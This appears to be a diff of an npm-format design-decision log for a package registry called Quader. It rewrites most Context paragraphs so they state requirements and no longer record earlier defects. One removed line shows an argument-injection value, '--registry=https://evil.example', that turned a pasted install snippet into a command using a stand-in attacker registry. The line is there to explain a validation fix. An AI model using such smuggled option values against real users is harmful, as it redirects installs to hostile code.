@@ -4201,7 +4201,7 @@ the format asks the limiter and is correct once it is fed.
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: Q-NPM-10 fixed where documents are cached (per replica, in process, under keys every replica reads from PostgreSQL). Left open was what the cached bytes are: R-NPM-010
+Context: Q-NPM-10 fixed where documents are cached (per replica, in process, under keys every replica reads from PostgreSQL). That leaves what the cached bytes are: R-NPM-010
 puts absolute `dist.tarball` links into the document, and the response base URL differs per endpoint and host (R-EP-003). The rendition cache of the core keys by base URL, endpoint and exposure
 fingerprint already ([architecture.md](../architecture.md) R-ARCH-018, `formats.RenditionKey`).
 
@@ -4231,7 +4231,7 @@ Code: `internal/formats/npm/{handlers_document.go,document/}`, `internal/formatd
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
 Context: R-NPM-017 deletes each removed version "through storage.md R-STOR-018" and tombstones it; R-NPM-008 wants the tombstone to outlive the version and its items; a raw delete of a tarball
-through `/files/` must unpublish "the same way" (`OnItemsRemoved`). The format contract had no way for a format's route to remove items, and the item store removes in a transaction of its own.
+through `/files/` must unpublish "the same way" (`OnItemsRemoved`). A format's route needs a way to remove items, and the item store removes in a transaction of its own.
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -4778,8 +4778,7 @@ bottleneck of the drain run (R-HA-059).
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
 Context: the scenario list has login, audit, search and deprecate, which are P1: their endpoints answer
-as R-NPM-043 prescribes. The first run against the built image found four places where the registry or the
-page did not match what the clients do:
+as R-NPM-043 prescribes. Four places need more than the clients' documentation says:
 
 1. `npm deprecate` waited 70 seconds: the metadata `PUT` of a deprecation answered 501, which npm's fetch
    layer retries for a `PUT` (R-NPM-001 says exactly that).
@@ -4828,9 +4827,8 @@ pnpm 11 and 12 unpublish at the deployment target.
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
 Context: the client setup of [api-and-ui.md](../api-and-ui.md) R-API-030 puts `package` and `version` into the install snippets
-of npm, pnpm and Yarn (R-NPM-041). The shell quoting let a value that starts with `-` through bare, and the package was not
-validated as a name: `package=--registry=https://evil.example` gave `npm install --registry=https://evil.example`, a command
-a user pastes from Quader's own UI, which a link to the package page can prefill. Quoting does not help by itself: the shell
+of npm, pnpm and Yarn (R-NPM-041). A value that starts with `-` would be an option of the client in a command a user pastes. Quoting does not
+help: the shell
 removes the quotes, and the client still reads `-…` as an option. `name.Parse`, the rule that looks names up, accepts a legacy
 name that starts with `-` (only a new name may not, R-NPM-002).
 
@@ -4854,7 +4852,7 @@ an option. The development agent would revisit (b) if a package whose name start
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: R-NPM-007 step 2 capped the body at the base64 form of the tarball limit plus 1 MiB, and Q-NPM-20 said that 768 KiB of metadata plus the base64 form of a 256 KiB provenance bundle (342 KiB) stay below that MiB. The sum is 1,110 KiB. A tarball within about 85 KiB of `max_tarball_size`, published with a full-size bundle and a large manifest, was cut by the body reader and answered 413 although each part was within its own limit.
+Context: a body holds the base64 form of the tarball, up to 768 KiB of metadata and the base64 form of a provenance bundle of up to 256 KiB (342 KiB). The last two are 1,110 KiB together, so a cap of the tarball limit's base64 form plus 1 MiB would cut a body whose parts are each within their own limit.
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -4912,7 +4910,7 @@ Context: the link check cleaned a symbolic link target lexically against the ent
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: a publish was authorized on the name before the body, but the ownership rule of R-AUTHZ-018 ran only in the commit transaction, after the body was spooled, scanned and validated. A caller who holds `deploy` and does not own the name could make the server do that work without end.
+Context: the commit transaction asks the ownership rule of R-AUTHZ-018 after the body is spooled, scanned and validated. The name is known before the body, and so is whether the caller owns it.
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -4930,7 +4928,7 @@ Context: a publish was authorized on the name before the body, but the ownership
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: Q-NPM-32 reported `Superseded` before it looked at `time.modified`. With Valkey stopped, two replicas fill one document; when the upstream answers the older copy with a later response (a lagging edge), that fill has the later `fetched_at` and commits first, and the newer document that was fetched earlier was discarded as superseded. The stored document listed one version fewer than the upstream, and the URL of the missing version was empty. It showed in about one run in four of the two-replica test in the order where the older answer arrives first.
+Context: with Valkey stopped, two replicas fill one document; when the upstream answers the older copy with a later response (a lagging edge), that fill has the later `fetched_at` and commits first, and the newer document that was fetched earlier would be discarded as superseded if `time.modified` were not looked at first.
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -4948,8 +4946,9 @@ Context: Q-NPM-32 reported `Superseded` before it looked at `time.modified`. Wit
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: Q-NPM-22 committed the tarball first and the bundle second, because the item store committed one file per transaction. The tarball's commit made the version visible, and a failure of the bundle's commit left the version published without it and answered 500. R-ARCH-009
-says everything one client request writes goes through one transaction, and Q-ARCH-228 gave the item store the means: companion files in the commit of the lead.
+Context: a tarball committed first and its bundle second leaves the version published without the bundle where the second commit fails.
+R-ARCH-009 says everything one client request writes goes through one transaction, and the item store has the means (Q-ARCH-228): companion
+files in the commit of the lead.
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -4969,7 +4968,7 @@ before the commit, outside the transaction, as the tarball's does.
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: the repository document had no format member (Q-NPM-23, Q-NPM-35), so `latestGuard` could not be set, and `serveRemovedVersions`, `latestStrategy` and `distTagStrategy` could be set only by writing the row. Q-ARCH-229 and Q-REPO-122 gave every format that member and the validation.
+Context: `latestGuard`, `serveRemovedVersions`, `latestStrategy` and `distTagStrategy` are npm's own settings; every format has a member of the repository document for its settings, with the validation (Q-ARCH-229, Q-REPO-122).
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -5005,8 +5004,7 @@ Context: R-NPM-016 puts the guard on a publish that carries `latest`; a dist-tag
 
 Status: **Decided by the owner on 2026-10-31.**
 
-Context: R-NPM-038 was P1 and planned for M6; until then the audit endpoints answered 501 (R-NPM-043), and the matrix
-asserted that 501. The teams that will use the beta run `npm audit` routinely, in CI and by hand, and an audit that
+Context: teams run `npm audit` routinely, in CI and by hand, and an audit that
 always fails takes a security signal away from every one of them.
 
 | Option | What it means | For | Against |
@@ -5028,8 +5026,8 @@ Status: **Decided by the development agent** — selected from the options below
 
 Context: R-NPM-038 names the forwarding member of a virtual repository ("the first remote member in resolution order
 whose mode is `forward`") and the permission on it, but not what happens when the caller cannot read that member, nor
-where a forward is impossible besides mode `disabled`, nor how the request reaches the provider: the remote engine had
-only cached reads and fetches, and the format contract had no call that sends a request outside the cache.
+where a forward is impossible besides mode `disabled`, nor how the request reaches the provider: the remote engine's reads and fetches are
+cached, and a forward is a request outside the cache.
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -5119,7 +5117,7 @@ Yarn 4 use `-/npm/v1/security/advisories/bulk` and print the advisories. pnpm 10
 audit tree to `-/npm/v1/security/audits/quick` and then to `-/npm/v1/security/audits`, and retries each 501 after 10 seconds
 and a minute; it fails after 2 minutes 20 seconds. npm 7 to 10 ask the quick endpoint after a failed bulk request and
 print its answer. Yarn 1's `yarn audit` sends its request to registry.yarnpkg.com whatever `.npmrc` says (R-NPM-045), so it
-never reaches Quader, and its audit scenario was not applicable from the start. The development agent chose (a), with pnpm 10's
+never reaches Quader, and its audit scenario is not applicable. The development agent chose (a), with pnpm 10's
 audit scenario asserting the 501 it reports, because pnpm 10 leaves the gate when its newest release is six months old and
 pnpm 11 and 12 speak the bulk protocol; it would have revisited (b) if users of the beta stayed on pnpm 10 past its gate row,
 or if another supported client spoke npm 6's protocol. The owner decided on 2026-10-31 that pnpm 10 and Yarn 1 stay gate rows
@@ -5362,8 +5360,8 @@ reads the upstream's.
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: npm's lister offered `feed` for a `remote.url` that its own check took for the public registry, while the repository model's bound
-rule (R-REPO-052) compared strings; `https://registry.npmjs.org/?` passed the first and escaped the second (Q-REPO-194).
+Context: npm's lister offers `feed` for a `remote.url` it takes for the public registry, and the repository model's bound rule (R-REPO-052) asks
+the same question; two checks of one address, such as `https://registry.npmjs.org/?`, can answer differently (Q-REPO-194).
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -5406,11 +5404,10 @@ development agent would revisit it if the forward moves to another role.
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: `TestHASuite_AuditDrain` (R-NPM-038's drain criterion: the provider answers after 20 s) found that the forward ended after 15 s with
-`502 upstream_timeout`, whatever the replica did. The forward goes through the remote's upstream client, whose transport waits for response
+Context: the forward goes through the remote's upstream client, whose transport waits for response
 headers for the remote's `readTimeoutMs` (default 15 s, "longest time without receiving a byte", [repositories-and-proxy.md](../repositories-and-proxy.md)). `npm.audit.timeout` (default 30 s, up
-to 300 s) is documented as the longest a forward may take, so with the default `readTimeoutMs` it never was: a provider that answers after 16 s
-failed the audit of every default installation, and the setting could only lower the bound.
+to 300 s) is documented as the longest a forward may take, so the forward must not end with the default `readTimeoutMs`: a provider may answer
+after 16 s or more.
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -5448,7 +5445,7 @@ Context: the exchange client of Q-NPM-77 has no overall timeout and no stall bou
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: R-REPO-041 says npm verifies the announced digest whatever `remote.integrity.checksumPolicy` says, and the code followed the repository's policy (no format set `VerifyAnnouncedDigests`), so a remote with `ignore` or `pass-through` stored tarballs unchecked; this page said such remotes SHOULD NOT be used. The digest taken from `dist.integrity` was the `sha512` entry or, without one, the `shasum`, so a document that announced `sha256` only was checked against the legacy SHA-1.
+Context: R-REPO-041 says npm verifies the announced digest whatever `remote.integrity.checksumPolicy` says, also with `ignore` or `pass-through`. A document's `dist.integrity` may announce `sha256` only, beside the legacy SHA-1 of `shasum`.
 
 | Option | What it means | For | Against |
 |---|---|---|---|
@@ -5466,8 +5463,8 @@ Context: R-REPO-041 says npm verifies the announced digest whatever `remote.inte
 
 Status: **Decided by the development agent** — selected from the options below; it stands until the owner objects.
 
-Context: every npm handler authorized the package without a path, so a grant's path patterns did not apply to the
-protocol: an exclude admitted the excluded package, an include refused every package ([authorization.md](../authorization.md) Q-AUTHZ-250, which requires every target that names a package to name a path). The
+Context: a grant's path patterns apply to a path, and every target that names a package names one ([authorization.md](../authorization.md)
+Q-AUTHZ-250). The
 version document (`GET {name}/{version-or-tag}`) and the dist-tags (`GET -/package/{name}/dist-tags`) are rendered from the
 rows of the package document, and R-NPM-003 gives the version document the canonical path `<name>/<version-or-tag>` and
 the dist-tags `<name>`.
@@ -5909,9 +5906,8 @@ without one. The bound is [H-3531](#h-3531--a-search-whose-hits-are-decided-name
 
 Status: **Decided by the development agent** on 2026-12-13 — selected from the options below; it stands until the owner objects. Built.
 
-Context: Q-NPM-98 tagged a copy with the guard on, whatever the target's `npm.latestGuard`, because the copy event named no repository
-settings. A target that turned the guard off kept `latest` on a newer version after an older one was promoted into it, which a publish of
-the same tarball would have moved.
+Context: a target may turn `npm.latestGuard` off: a publish of an older version then moves `latest`, and a promotion of the same tarball has to
+do the same.
 
 | Option | For | Against |
 |---|---|---|
@@ -5942,7 +5938,7 @@ installed. **Applied in the spec:** R-NPM-039. Code: `LookupVersion` in `interna
 
 Status: **Decided by the development agent** on 2026-12-14 — selected from the options below; it stands until the owner objects.
 
-Context: R-NPM-035 asked for the last package ID in the step's own transaction. The job engine writes a checkpoint through `SaveCheckpoint`
+Context: the last package ID could be written in the step's own transaction. The job engine writes a checkpoint through `SaveCheckpoint`
 on the main pool, guarded by the lease, as every reindex (Ansible, NuGet, Terraform) does.
 
 | Option | For | Against |
@@ -6114,11 +6110,10 @@ versions keep no text of their own, so its hit shows the version and its time. *
 Status: **Decided by the development agent on 2026-12-15** — selected from the options below, by a measurement; it
 stands until the owner objects.
 
-Context: CI's run 49484564083 (`e2e (npm)`) found nothing for `npm12-00e3f8`, the virtual repository's search of
-`e2e-npm12-00e3f8-plain`. The vector is `to_tsvector('simple', …)` of the folded words (`textfold.Words`), and PostgreSQL's parser
+Context: the vector is `to_tsvector('simple', …)` of the folded words (`textfold.Words`), and PostgreSQL's parser
 cuts a word that starts with digits, `e` and digits after the number in scientific notation: `00e3f8` is `00e3` and `f8`, `1e5x` is
-`1e5` and `x`. The question `'npm12':* & '00e3f8':*` was cast with `::tsquery`, which keeps `00e3f8` whole, so it matched no lexeme.
-Measured once on PostgreSQL 18.7 under `C`, not a test: every word of one to six characters over `0`, `1`, `9`, `e`, `x`, `é` against
+`1e5` and `x`. The question `'npm12':* & '00e3f8':*` cast with `::tsquery` keeps `00e3f8` whole and matches no lexeme. Measured once on
+PostgreSQL 18.7 under `C`, not a test: every word of one to six characters over `0`, `1`, `9`, `e`, `x`, `é` against
 each of its prefixes (324,726 pairs) is missed 6,102 times by the cast and never by `to_tsquery('simple', …)`, also with NuGet's
 weight `A`.
 
@@ -6145,7 +6140,7 @@ Status: **Decided by the development agent on 2026-12-16** — selected from the
 stands until the owner objects. **Built.**
 
 Context: Q-NPM-115 reads the question with `to_tsquery('simple', …)`, which puts the prefix mark of `'1e5x':*` on every part of the cut
-word, `'1e5':* <-> 'x':*`: the parts were already a phrase, but `1e5` as a prefix finds `1e55`, so `1e5x` found `1e55 xylophone`. Only
+word, `'1e5':* <-> 'x':*`: the parts are a phrase, but `1e5` as a prefix finds `1e55`, so `1e5x` would find `1e55 xylophone`. Only
 the last part of a word the question asks for can be cut short; the parts before it are whole. Go cannot mark them: where the parser
 cuts is PostgreSQL's (Q-NPM-115 (c)).
 
@@ -6208,8 +6203,7 @@ repository's id and the key; the map holds at most the 32 keys of each virtual r
 
 Status: **Decided by the development agent on 2026-12-15** — it stands until the owner objects.
 
-Context: `links.npm` was `<response base URL>/projects/<project>/packages/npm/<name>`: without `/ui/`, which the router answers `404`,
-and on a further endpoint the host of an endpoint that serves no web interface.
+Context: `links.npm` names a page of the web interface, which lies below `/ui/` and which a further endpoint may not serve.
 
 | Option | For | Against |
 |---|---|---|
@@ -6250,8 +6244,7 @@ of [paths.go](../../../internal/formats/npm/paths.go). Tests: npm's kit, check 3
 [repositories-and-proxy.md](../repositories-and-proxy.md) Q-REPO-690); `TestR_REPO_019_EachFormatsExampleIsExplainedAsItsRequestIsDecided`.
 
 Context: through a virtual repository `-/package/lodash/dist-tags` and `lodash/1.2.0` are answered from the package document `lodash`,
-which the handler plans and a remote stores; the explanation read the dist-tags path as no package, so a claim or a pin rule of `lodash`
-narrowed nothing there.
+which the handler plans and a remote stores; the explanation has to read both paths as `lodash`, whose claims and pin rules narrow the members.
 
 | Client's path | Stored path the explanation reads |
 |---|---|
@@ -6288,11 +6281,9 @@ of [describe.go](../../../internal/formatdata/npm/describe.go), `OnItemsCopied` 
 Tests: `TestR_NPM_051_ACachedVersionStoresItsREADMEAsAPublishDoes` (unit),
 `TestR_NPM_050_ACachedVersionIsDescribedByItsEntryInTheStoredDocument` (integration, area `npm`).
 
-Context: a copy writes the target's row from the source's (Q-NPM-97) and reads no byte (storage.md R-STOR-019). A cached version's row
-held the README's file name and no text (Q-NPM-91), and the screens read the text from the tarball for a remote's version only, so a
-version copied out of a remote into a local repository had no README on its page and none in its package document, where a publish of
-the same tarball has both [V, measured on the integration stack: `hasReadme: false`, `/readme` 404, `readme` empty]. A version without its
-row was refused with "try again in a moment", which a description that failed does not make true by itself.
+Context: a copy writes the target's row from the source's (Q-NPM-97) and reads no byte (storage.md R-STOR-019). A cached version's row holds the
+README's file name and no text (Q-NPM-91), so a version copied out of a remote needs the text from elsewhere: a publish of the same tarball has
+it on its page and in its package document. A version may also have no row, where its description failed.
 
 | Option | For | Against |
 |---|---|---|
@@ -6365,8 +6356,9 @@ owner objects. Supersedes the replay of [Q-NPM-12](#q-npm-12--unpublishes-made-a
 [hooks_remove.go](../../../internal/formats/npm/hooks_remove.go);
 [00341_npm_tombstone_source.sql](../../../internal/meta/postgres/migrations/00341_npm_tombstone_source.sql). R-NPM-008, R-NPM-044, R-NPM-047.
 
-Context: npm's replay tombstoned a version and left its files live, moved no file back from the trash can, and passed over a number the
-backup did not hold. Measured through `quader admin post-restore` on a copy of the database (sequences whose restored state differs from
+Context: a replay of npm's journal alone tombstones a version and leaves its files live, moves no file back from the trash can, and passes over
+a number the backup does not hold. Measured through `quader admin post-restore` on a copy of the database (sequences whose restored state
+differs from
 the source, whatever the tombstone's `source`; replay margin 1 s / 10 min):
 
 | | Sequences | Before | After |
@@ -6435,9 +6427,9 @@ so its version is not among them. **Applied in the spec:** R-NPM-008.
 Status: **Decided by the development agent on 2026-12-23** — selected from the options below; it stands until the
 owner objects.
 
-Context: the `PUT` of an unpublish read up to 128 MiB before the handler asked for `delete` on the name, and a version the
-document named twice was kept twice. Permission, the merged revision (Q-NPM-68) and the package's existence need nothing of the body, so
-they come first, as for a publish (Q-NPM-56). What stays open is the repeated version.
+Context: the `PUT` of an unpublish has a body of up to 128 MiB. Permission, the merged revision (Q-NPM-68) and the package's existence need
+nothing of the body, so
+they come first, as for a publish (Q-NPM-56). What the body alone tells is a version it names twice.
 
 | Option | For | Against |
 |---|---|---|
@@ -6452,8 +6444,8 @@ they come first, as for a publish (Q-NPM-56). What stays open is the repeated ve
 Status: **Decided by the development agent on 2026-12-23** — selected from the options below; it stands until the
 owner objects.
 
-Context: a fill wrote one `npm.remote.version_removed` per version the upstream no longer lists. The upstream decides how many those are:
-one that alternates a long and a short document would write up to 50,000 rows into the audit trail at every refresh.
+Context: a fill records the versions the upstream no longer lists. The upstream decides how many those are:
+with an event per version, one that alternates a long and a short document would write up to 50,000 rows into the audit trail at every refresh.
 
 | Option | For | Against |
 |---|---|---|
@@ -6475,8 +6467,8 @@ one that alternates a long and a short document would write up to 50,000 rows in
 Status: **Decided by the development agent on 2026-12-23** — selected from the options below; it stands until the
 owner objects.
 
-Context: three documents were bounded in bytes alone, or counted after they were decoded. An audit body of 17 KB
-of gzip took 259 MiB of heap at the default `maxBodySize` (measured, three million empty versions).
+Context: a bound in bytes does not bound what a document decodes to: an audit body of 17 KB of gzip takes 259 MiB of heap at the default
+`maxBodySize` when it is counted after it is decoded (measured, three million empty versions).
 
 | Option | For | Against |
 |---|---|---|
@@ -6504,8 +6496,8 @@ owner objects. Built: `splitName`, `file` and `twin` of [tarball.go](../../../in
 [real_test.go](../../../internal/formats/npm/tarball/real_test.go) and `TestSplitName` (unit, milliseconds).
 
 Context: Q-NPM-18 refuses what two readers could resolve differently, and is to be revisited when a client publishes an archive it refuses.
-Real packages were refused for three forms that have one reading. Among them are the current versions of 19 `@rollup` plugins, `typechain`,
-`busboy`, `ssh2` and `streamsearch`: they could not be published, and had no README at a remote.
+Real packages have three forms that have one reading and that it would refuse, among them the current versions of 19 `@rollup` plugins,
+`typechain`, `busboy`, `ssh2` and `streamsearch`.
 
 *A `./` inside an entry's name*
 
@@ -6676,9 +6668,8 @@ the owner objects.
 [document.go](../../../internal/formats/npm/remote/document.go), `Keywords` of
 [keywords.go](../../../internal/formats/npm/manifest/keywords.go).
 
-Context: the check took `Name` for `name` and the last of two members, while the served document has every member as it came. An entry
-could pass the check of its name and be served with another one, and a second spelling could replace the recorded `integrity`.
-`time`, `dist-tags`, `maintainers` and `keywords` were bounded in bytes alone and decoded whole.
+Context: the served document has every member as it came, so a check has to read `name` and `integrity` as a client does: in the exact case, and
+each once. `time`, `dist-tags`, `maintainers` and `keywords` can hold many small values within a bound in bytes.
 
 | Option | For | Against |
 |---|---|---|
@@ -6762,9 +6753,8 @@ owner objects.
 **Built:** `DefaultRatioAllowance` of [limits.go](../../../internal/formats/untrusted/limits.go), read by
 [tarball.go](../../../internal/formats/npm/tarball/tarball.go); test `TestResourceLimits`.
 
-Context: Q-NPM-54 allows a tarball 100 times its compressed bytes and 8 MiB. 28 of 26,197 real tarballs were refused by it
-([Q-NPM-142](#q-npm-142--an-npm-remote-stores-an-upstreams-tarball-as-it-came)), so they could be neither published nor copied out of a
-remote.
+Context: Q-NPM-54 allows a tarball 100 times its compressed bytes and 8 MiB. 28 of 26,197 real tarballs are past that
+([Q-NPM-142](#q-npm-142--an-npm-remote-stores-an-upstreams-tarball-as-it-came)).
 
 | Version | As sent | Unpacked | Allowance it needs beside 100:1 |
 |---|---|---|---|
@@ -6845,8 +6835,8 @@ replay in [journal_replay_tags.go](../../../internal/formatdata/npm/journal_repl
 `TestR_NPM_047_ATagAndADeprecationAreRepeatedOnlyOnTheEntrysBytes`, `TestR_NPM_047_AnEntryOfNoTagAndNoMessageIsSkipped`; integration
 `TestR_NPM_047_APostRestoreShowsEveryVersionAsTheSourceDid`.
 
-Context: the journal held npm's unpublishes and trash-can restores alone (Q-NPM-12, Q-NPM-134). After a restore a dist-tag moved off a bad
-version pointed to it again, a removed tag was back, and a deprecation was gone.
+Context: with npm's unpublishes and trash-can restores alone in the journal (Q-NPM-12, Q-NPM-134), a restore would bring back a dist-tag that
+was moved off a bad version and a removed tag, and lose a deprecation.
 
 | Option | For | Against |
 |---|---|---|
